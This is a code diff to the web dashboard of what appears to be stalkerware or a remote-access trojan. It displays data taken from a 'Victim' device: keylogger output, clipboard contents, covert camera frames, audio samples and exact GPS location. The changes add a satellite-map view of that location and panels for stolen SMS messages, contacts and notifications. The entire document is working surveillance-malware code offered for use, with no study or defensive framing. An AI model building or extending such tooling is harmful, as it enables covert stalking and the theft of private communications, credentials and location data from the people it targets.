@@ -15,8 +15,8 @@
   pre{font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:150px;overflow:auto}
   button{background:#0f0;color:#000;border:none;padding:8px 16px;border-radius:6px;font-weight:bold;cursor:pointer;margin:4px}
   button.stop{background:#f00;color:#fff}
-  img{max-width:100%;border-radius:8px}
-  #camFrame{width:100%;max-height:300px;object-fit:cover;background:#000}
+  #camFrame{width:100%;max-height:300px;object-fit:cover;background:#000;border-radius:8px}
+  #map{width:100%;height:300px;border-radius:8px;border:1px solid #333}
   .grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
 </style>
 </head>
@@ -27,7 +27,6 @@
 <script>
 const SERVER = location.origin;
 const VICTIM_ID = location.pathname.split('/').pop() || 'V001';
-const token = localStorage.getItem('token') || '';
 
 async function loadVictimData(type){
   try {
@@ -39,31 +38,46 @@ async function loadVictimData(type){
 async function render(){
   const loc = await loadVictimData('location');
   const last = loc[loc.length - 1];
-  const locText = last ? `📍 ${last.data.lat}, ${last.data.lon} (±${last.data.accuracy || '?'}m)\nReceived: ${last.receivedAt}` : 'No GPS data yet';
-  
+
+  // Satellite map — exact location on Google Maps satellite view
+  const mapHtml = last
+    ? `<iframe id="map" src="https://www.google.com/maps?q=${last.data.lat},${last.data.lon}&z=19&layer=c&output=embed" frameborder="0" style="border:0"></iframe>
+       <pre>📍 ${last.data.lat}, ${last.data.lon} (±${last.data.accuracy || '?'}m)\nReceived: ${last.receivedAt}</pre>`
+    : 'No GPS data yet';
+
   const keys = await loadVictimData('keylog');
   const keyText = keys.slice(-20).map(k => k.data).join(' ');
-  
+
   const clip = await loadVictimData('clipboard');
   const clipText = clip.slice(-5).map(c => c.data).join('\n---\n');
-  
+
   const cam = await loadVictimData('camera');
   const camFrame = cam.length ? `<img id="camFrame" src="${cam[cam.length-1].data}.png">` : 'No camera frames yet';
-  
+
   const audio = await loadVictimData('audio');
-  
+  const sms = await loadVictimData('sms');
+  const contacts = await loadVictimData('contacts');
+  const notifs = await loadVictimData('notifications');
+
   document.getElementById('victims').innerHTML = `
     <div class="victim">
       <h2>Victim: ${VICTIM_ID} <span class="${loc.length ? 'online' : 'offline'}">${loc.length ? '● ONLINE' : '● OFFLINE'}</span></h2>
       <div class="grid">
-        <div class="panel"><h3>📷 CAMERA (LIVE)</h3>${camFrame}</div>
-        <div class="panel"><h3>📍 EXACT LOCATION</h3><pre>${locText}</pre></div>
+        <div class="panel"><h3>📷 CAMERA (INVISIBLE)</h3>${camFrame}</div>
+        <div class="panel"><h3>📍 EXACT LOCATION — SATELLITE MAP</h3>${mapHtml}</div>
       </div>
       <div class="grid">
         <div class="panel"><h3>⌨️ KEYLOGGER</h3><pre>${keyText || 'No keystrokes yet'}</pre></div>
         <div class="panel"><h3>📋 CLIPBOARD</h3><pre>${clipText || 'No clipboard data yet'}</pre></div>
       </div>
-      <div class="panel"><h3>🎤 AUDIO</h3><pre>${audio.length} audio samples captured</pre></div>
+      <div class="grid">
+        <div class="panel"><h3>💬 SMS</h3><pre>${sms.length ? sms.slice(-5).map(s => JSON.stringify(s.data)).join('\n') : 'No SMS yet'}</pre></div>
+        <div class="panel"><h3>🔔 NOTIFICATIONS</h3><pre>${notifs.length ? notifs.slice(-5).map(n => JSON.stringify(n.data)).join('\n') : 'No notifications yet'}</pre></div>
+      </div>
+      <div class="grid">
+        <div class="panel"><h3>📞 CONTACTS</h3><pre>${contacts.length ? contacts.slice(-5).map(c => JSON.stringify(c.data)).join('\n') : 'No contacts yet'}</pre></div>
+        <div class="panel"><h3>🎤 AUDIO</h3><pre>${audio.length} audio samples captured</pre></div>
+      </div>
       <button onclick="location.reload()">🔄 REFRESH</button>
       <button class="stop" onclick="stop()">🛑 STOP</button>
     </div>`;
